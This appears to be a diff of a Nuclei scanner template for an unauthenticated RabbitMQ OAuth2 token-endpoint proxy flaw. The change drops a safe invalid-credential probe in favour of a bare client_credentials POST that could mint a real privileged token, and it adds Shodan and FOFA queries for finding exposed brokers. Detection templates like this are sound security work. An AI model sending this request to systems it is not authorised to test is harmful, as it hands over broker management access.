@@ -1,32 +1,26 @@
-id: rabbitmq-oauth2-token-proxy-bypass
+id: rabbitmq-oauth2-token-proxy-unauth
 
 info:
-  name: RabbitMQ OAuth2 Token Proxy - Unauthenticated Forbidden Grant Forwarding
-  author: alex700
+  name: RabbitMQ - Unauthenticated OAuth2 Token Endpoint Proxy
+  author: 0x_Akoko
   severity: critical
   description: |
-    RabbitMQ management's OAuth2 token proxy forwarded client_credentials requests
-    from unauthenticated callers before the grant-type restriction was added.
-    On affected OAuth2 configurations, a permissive identity provider can mint
-    privileged tokens. This check uses deliberately invalid client credentials
-    and identifies forbidden forwarding from the provider's invalid_client
-    response; it does not request a usable token.
-  impact: |
-    On affected OAuth2 configurations, an unauthenticated network peer could
-    obtain a signed access token and gain management or messaging privileges.
-  remediation: |
-    Upgrade RabbitMQ to 4.4.1, 4.3.8, 4.2.13, or a later fixed release.
+    RabbitMQ management plugin exposes an unauthenticated OAuth2 token endpoint proxy at /js/oidc-oauth/token-endpoint/ that forwards token requests to the configured identity provider with the broker's client secret injected. This allows unauthenticated attackers to mint privileged OAuth2 tokens using the broker's registered client identity.
   reference:
     - https://github.com/rabbitmq/rabbitmq-server/security/advisories/GHSA-cfvg-5q96-8mhm
     - https://github.com/rabbitmq/rabbitmq-server/pull/17937
   classification:
+    cvss-metrics: CVSS:4.0/AV:N/AC:L/AT:P/PR:N/UI:N/VC:H/VI:H/VA:N/SC:N/SI:N/SA:N
+    cvss-score: 9.1
     cwe-id: CWE-306
   metadata:
+    verified: false
     max-request: 2
-    verified: true
     vendor: rabbitmq
     product: rabbitmq
-  tags: rabbitmq,oauth2,auth-bypass,ghsa,ghsa-cfvg-5q96-8mhm
+    shodan-query: http.favicon.hash:-1898060815
+    fofa-query: app="RabbitMQ"
+  tags: rabbitmq,oauth2,unauth,token-proxy,misconfig
 
 flow: http(1) && http(2)
 
@@ -36,42 +30,35 @@ http:
         GET /js/oidc-oauth/bootstrap.js HTTP/1.1
         Host: {{Hostname}}
 
-    matchers-condition: and
-    matchers:
-      - type: status
-        status:
-          - 200
-        internal: true
-      - type: regex
-        part: body
-        regex:
-          - '"oauth_resource_servers":\{(?:"[^"]+":\{[^{}]*\},)*"[^"]+":\{[^{}]*"use_token_endpoint_proxy":true'
-        internal: true
-
     extractors:
       - type: regex
-        name: resource_id
+        name: rsid
         part: body
-        group: 1
         regex:
-          - '"oauth_resource_servers":\{(?:"[^"]+":\{[^{}]*\},)*"([^"]+)":\{[^{}]*"use_token_endpoint_proxy":true'
+          - '"id":"([^"]+)"'
+        group: 1
+        internal: true
+
+    matchers:
+      - type: dsl
+        dsl:
+          - 'status_code == 200'
+          - 'contains_all(body, "use_token_endpoint_proxy","oauth_client_id")'
+        condition: and
         internal: true
 
   - raw:
       - |
-        POST /js/oidc-oauth/token-endpoint/{{resource_id}} HTTP/1.1
+        POST /js/oidc-oauth/token-endpoint/{{rsid}} HTTP/1.1
         Host: {{Hostname}}
         Content-Type: application/x-www-form-urlencoded
 
-        grant_type=client_credentials&client_id=probe-{{randstr}}&client_secret=probe-{{randstr}}
+        grant_type=client_credentials
 
-    matchers-condition: and
     matchers:
-      - type: status
-        status:
-          - 400
-          - 401
-      - type: regex
-        part: body
-        regex:
-          - '"error"\s*:\s*"invalid_client"'
+      - type: dsl
+        dsl:
+          - 'contains(content_type, "json")'
+          - 'contains(to_lower(header), "no-store")'
+          - '!contains(body, "unsupported_grant_type")'
+        condition: and
